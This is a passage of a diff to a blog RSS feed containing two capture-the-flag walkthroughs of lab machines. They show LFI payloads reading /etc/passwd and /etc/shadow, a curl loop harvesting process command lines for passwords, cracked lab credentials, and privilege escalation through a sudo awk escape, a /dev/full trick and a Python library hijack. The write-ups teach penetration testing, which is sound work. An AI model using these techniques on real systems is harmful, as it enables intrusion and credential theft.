+</span></span></span><span style="display:flex;"><span>-fs <span style="color:#ae81ff">0</span>
+</span></span></code></pre></div><p>The vulnerable parameter was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>file
+</span></span></code></pre></div><p>The application allowed arbitrary file reads:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/file.php?file=/etc/passwd
+</span></span></code></pre></div><p>The passwd file revealed a local user:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>welcome
+</span></span></code></pre></div><hr>
+<h2 id="system-enumeration-through-lfi">System Enumeration Through LFI</h2>
+<p>Reading normal files did not immediately provide credentials.</p>
+<p><img alt="Contents of /etc/passwd" loading="lazy" src="/images/hmv/yuan114/etc_passwd.png"></p>
+<p>I attempted to access SSH keys from the user&rsquo;s home directory, but no useful information was obtained.</p>
+<p>Because the vulnerability allowed arbitrary file reads, I started checking the <code>/proc</code> filesystem.</p>
+<p>The <code>/proc</code> filesystem contains runtime information about running processes, including command-line arguments. Sensitive information such as passwords or tokens can sometimes appear there.</p>
+<p>Using the LFI vulnerability, I enumerated process command lines:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#66d9ef">for</span> i in <span style="color:#f92672">{</span>1..1000<span style="color:#f92672">}</span>; <span style="color:#66d9ef">do</span>
+</span></span><span style="display:flex;"><span>    curl -s <span style="color:#e6db74">&#34;http://10.10.10.16/file.php?file=/proc/</span>$i<span style="color:#e6db74">/cmdline&#34;</span> | strings
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">done</span>
+</span></span></code></pre></div><p>A process command line exposed the user&rsquo;s password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>6WXqj9Vc2tdXQ3TN0z54
+</span></span></code></pre></div><p><img alt="Recovered password" loading="lazy" src="/images/hmv/yuan114/found_user_passwd.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: welcome
+</span></span><span style="display:flex;"><span>Password: 6WXqj9Vc2tdXQ3TN0z54
+</span></span></code></pre></div><p>SSH access was successful.</p>
+<p><img alt="SSH as welcome" loading="lazy" src="/images/hmv/yuan114/ssh_as_welcome.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h2 id="sudo-enumeration">sudo Enumeration</h2>
+<p>The first thing I checked was sudo permissions:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>The user could execute the following scripts as root without a password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/opt/read.sh
+</span></span><span style="display:flex;"><span>/opt/short.sh
+</span></span></code></pre></div><p><img alt="sudo permissions" loading="lazy" src="/images/hmv/yuan114/sudo_l.png"></p>
+<p>The scripts were not writable, so I checked the source code.</p>
+<hr>
+<h2 id="script-analysis">Script Analysis</h2>
+<p><img alt="Script source" loading="lazy" src="/images/hmv/yuan114/src.png"></p>
+<p>The script uses:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>My_guess<span style="color:#f92672">=</span>$RANDOM
+</span></span></code></pre></div><p>I was not familiar with <code>$RANDOM</code> at first and assumed it was related to a process ID. If that was the case, brute-forcing it would not be practical.</p>
+<p><img alt="Test short.sh" loading="lazy" src="/images/hmv/yuan114/maybe_pcid.png"></p>
+<p>Looking at the last line:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#f92672">[</span> <span style="color:#e6db74">&#34;</span>$1<span style="color:#e6db74">&#34;</span> !<span style="color:#f92672">=</span> <span style="color:#e6db74">&#34;</span>$My_guess<span style="color:#e6db74">&#34;</span> <span style="color:#f92672">]</span> <span style="color:#f92672">&amp;&amp;</span> echo <span style="color:#e6db74">&#34;Nop&#34;</span> <span style="color:#f92672">||</span> bash -i
+</span></span></code></pre></div><p>it is just another way of writing the <code>if</code> statement above it.</p>
+<p>The interesting part is the <code>echo</code> command. If <code>echo</code> fails, the <code>||</code> condition is triggered and the script executes:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bash -i
+</span></span></code></pre></div><p>So instead of guessing the random value, the goal is to make <code>echo</code> fail.</p>
+<hr>
+<h2 id="exploiting-the-script">Exploiting the Script</h2>
+<p>I used <code>/dev/full</code> to force the output operation to fail.</p>
+<p>Unlike <code>/dev/null</code>, which discards output normally, <code>/dev/full</code> returns an error whenever something is written to it.</p>
+<p>Reference:</p>
+<ul>
+<li><a href="https://en.wikipedia.org/wiki//dev/full">https://en.wikipedia.org/wiki//dev/full</a></li>
+</ul>
+<p>By redirecting the output to <code>/dev/full</code>, <code>echo</code> fails and the script executes:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bash -i
+</span></span></code></pre></div><p>giving a root shell.</p>
+<p><img alt="Exploit" loading="lazy" src="/images/hmv/yuan114/exploit.png"></p>
+<p>The shell worked, but commands like <code>id</code> did not show any output because stdout was still redirected.</p>
+<p>Redirecting stdout back to the terminal fixed it:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>exec 1&gt;/dev/tty
+</span></span></code></pre></div><p><img alt="Output restored" loading="lazy" src="/images/hmv/yuan114/fix_op.png"></p>
+<p>After restoring the output, the root shell was fully usable and the flags and credentials were collected.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<p><img alt="Flags and passwords" loading="lazy" src="/images/hmv/yuan114/flags_passwd.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>welcome:6WXqj9Vc2tdXQ3TN0z54
+</span></span><span style="display:flex;"><span>root:6aq56zxVseLt7oApVBc1
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<h2 id="user-flag">User Flag</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>flag{user-210f652e7e3b7e7359e523ef04e96295}
+</span></span></code></pre></div><h2 id="root-flag">Root Flag</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>flag{root-c3dbe270140775bb9fc6eaa2559f914f}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Jabita - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/jabita/</link>
       <pubDate>Tue, 07 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/jabita/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.15&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through a Local File Inclusion vulnerability, and escalate privileges through sudo misconfigurations and Python library hijacking.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/jabita/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.15 -- -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.10.10.15:22
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.10.10.15:80
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;hr&gt;
-&lt;h3 id=&#34;nmap&#34;&gt;Nmap&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;nmap -sSCV -A -p22,80 -oA nmap/22_80 --min-rate&lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt;&lt;span style=&#34;color:#ae81ff&#34;&gt;1000&lt;/span&gt; 10.10.10.15
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results-1&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.9p1 Ubuntu 3 (Ubuntu Linux; protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    Apache httpd 2.4.52 ((Ubuntu))
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;OS: Linux
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only SSH and HTTP were exposed, so web enumeration was the obvious next step.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Jabita machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.15</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through a Local File Inclusion vulnerability, and escalate privileges through sudo misconfigurations and Python library hijacking.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/hmv/jabita/vm.png"></p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.15 -- -A -oA nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Open 10.10.10.15:22
+</span></span><span style="display:flex;"><span>Open 10.10.10.15:80
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>PORT   STATE SERVICE
+</span></span><span style="display:flex;"><span>22/tcp open  ssh
+</span></span><span style="display:flex;"><span>80/tcp open  http
+</span></span></code></pre></div><hr>
+<h3 id="nmap">Nmap</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -sSCV -A -p22,80 -oA nmap/22_80 --min-rate<span style="color:#f92672">=</span><span style="color:#ae81ff">1000</span> 10.10.10.15
+</span></span></code></pre></div><h3 id="results-1">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.9p1 Ubuntu 3 (Ubuntu Linux; protocol 2.0)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache httpd 2.4.52 ((Ubuntu))
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Service Info:
+</span></span><span style="display:flex;"><span>OS: Linux
+</span></span></code></pre></div><p>Only SSH and HTTP were exposed, so web enumeration was the obvious next step.</p>
+<hr>
+<h2 id="web-enumeration">Web Enumeration</h2>
+<p>Browsing to port 80 revealed a simple webpage with no immediately useful information.</p>
+<p><img alt="HTTP homepage" loading="lazy" src="/images/hmv/jabita/http.png"></p>
+<p>Inspecting the page source also revealed nothing interesting.</p>
+<p>I also checked for <code>robots.txt</code>, but no useful entries were found.</p>
+<p><img alt="No robots.txt" loading="lazy" src="/images/hmv/jabita/no_robots.png"></p>
+<hr>
+<h3 id="directory-enumeration">Directory Enumeration</h3>
+<p>Since the default page did not provide any useful information, I performed directory brute forcing.</p>
+<p>A hidden directory named:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>building
+</span></span></code></pre></div><p>was discovered.</p>
+<p><img alt="Directory brute force" loading="lazy" src="/images/hmv/jabita/dir_brute_force.png"></p>
+<p>Inspecting the source code revealed a parameter that appeared to load files from the server.</p>
+<p>The first thing to test was a Local File Inclusion vulnerability.</p>
+<p>Reference:</p>
+<ul>
+<li><a href="https://hacktricks.wiki/en/pentesting-web/file-inclusion/index.html">https://hacktricks.wiki/en/pentesting-web/file-inclusion/index.html</a></li>
+</ul>
+<p><img alt="Source code" loading="lazy" src="/images/hmv/jabita/building_src.png"></p>
+<p>Testing the parameter with <code>/etc/passwd</code> confirmed the vulnerability.</p>
+<p><img alt="Successful LFI" loading="lazy" src="/images/hmv/jabita/suc_lfi.png"></p>
+<p>The output revealed two local users:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>jack
+</span></span><span style="display:flex;"><span>jaba
+</span></span></code></pre></div><p>It also revealed that LXD was installed on the machine.</p>
+<hr>
+<h3 id="reading-sensitive-files">Reading Sensitive Files</h3>
+<p>After confirming the LFI vulnerability, I continued enumerating sensitive files.</p>
+<p>Attempts to read files from user home directories, such as:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>.bash_history
+</span></span><span style="display:flex;"><span>.bashrc
+</span></span></code></pre></div><p>were unsuccessful due to permission restrictions.</p>
+<p>However, <code>/etc/shadow</code> was readable through the vulnerable parameter.</p>
+<p><img alt="Shadow via LFI" loading="lazy" src="/images/hmv/jabita/shadow_lfi.png"></p>
+<p>The password hashes for the local users were exposed:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>root:$y$j9T$avXO7BCR5/iCNmeaGmMSZ0$gD9m7w9/zzi1iC9XoaomnTHTp0vde7smQL1eYJ1V3u1
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>jack:$6$xyz$FU1GrBztUeX8krU/94RECrFbyaXNqU8VMUh3YThGCAGhlPqYCQryXBln3q2J2vggsYcTrvuDPTGsPJEpn/7U.0
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>jaba:$y$j9T$pWlo6WbJDbnYz6qZlM87d.$CGQnSEL8aHLlBY/4Il6jFieCPzj7wk54P8K4j/xhi/1
+</span></span></code></pre></div><p>I attempted to crack the hashes using John the Ripper.</p>
+<p>The password for <code>jack</code> was successfully recovered.</p>
+<p><img alt="John cracking" loading="lazy" src="/images/hmv/jabita/john_jack.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: jack
+</span></span><span style="display:flex;"><span>Password: joaninha
+</span></span></code></pre></div><p>SSH access was successful.</p>
+<p><img alt="SSH as jack" loading="lazy" src="/images/hmv/jabita/suc_ssh_jack.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="jack--jaba">jack → jaba</h3>
+<p>The first thing I checked was sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="sudo permissions" loading="lazy" src="/images/hmv/jabita/sudo_l_jack.png"></p>
+<p>The user <code>jack</code> could execute <code>awk</code> as <code>jaba</code> without supplying a password.</p>
+<p>Attempts to access <code>jaba</code>&rsquo;s home directory were unsuccessful because of permission restrictions.</p>
+<p><img alt="No permission" loading="lazy" src="/images/hmv/jabita/no_perm_home.png"></p>
+<p>Using GTFOBins and the awk documentation, I found that <code>awk</code> can execute arbitrary system commands.</p>
+<p>The following command spawned a shell as <code>jaba</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -u jaba /usr/bin/awk <span style="color:#e6db74">&#39;BEGIN {system(&#34;/bin/sh&#34;)}&#39;</span>
+</span></span></code></pre></div><p><img alt="AWK exploit" loading="lazy" src="/images/hmv/jabita/exp_awk_sudo_jaba.png"></p>
+<hr>
+<h3 id="jaba--root">jaba → root</h3>
+<p>After switching to <code>jaba</code>, I found the user flag and a Python history file.</p>
+<p>Reading <code>.python_history</code> revealed:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>chmod u+s /bin/bash
+</span></span></code></pre></div><p><img alt="Python history" loading="lazy" src="/images/hmv/jabita/flag_py_hist.png"></p>
+<p>This suggested that a SUID binary might have been created.</p>
+<p>I searched for SUID files:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -perm -4000 -type f 2&gt;/dev/null
+</span></span></code></pre></div><p>However, no unusual SUID binaries were found.</p>
+<p><img alt="No SUID" loading="lazy" src="/images/hmv/jabita/find_no_suid.png"></p>
+<p>Running <code>sudo -l</code> again revealed a more interesting entry.</p>
+<p><img alt="sudo -l jaba" loading="lazy" src="/images/hmv/jabita/sudo_l_jaba.png"></p>
+<p>The user could execute:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/bin/python3 /usr/bin/clean.py
+</span></span></code></pre></div><p>as root.</p>
+<hr>
+<h4 id="python-library-hijacking">Python Library Hijacking</h4>
+<p>Inspecting <code>clean.py</code> showed that it imported a custom module:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">import</span> wild
+</span></span></code></pre></div><p>I searched for the module location:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -name wild.py -ls 2&gt;/dev/null
+</span></span></code></pre></div><p>The discovered <code>wild.py</code> file was writable by all users.</p>
+<p>I replaced its contents with:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">import</span> os
+</span></span><span style="display:flex;"><span>os<span style="color:#f92672">.</span>system(<span style="color:#e6db74">&#34;bash -i&#34;</span>)
+</span></span></code></pre></div><p>Running the allowed sudo command executed the modified module as root.</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/jabita/su_root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>jack:joaninha
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:2e0942f09699435811c1be613cbc7a39
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:f4bb4cce1d4ed06fc77ad84ccf70d3fe
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
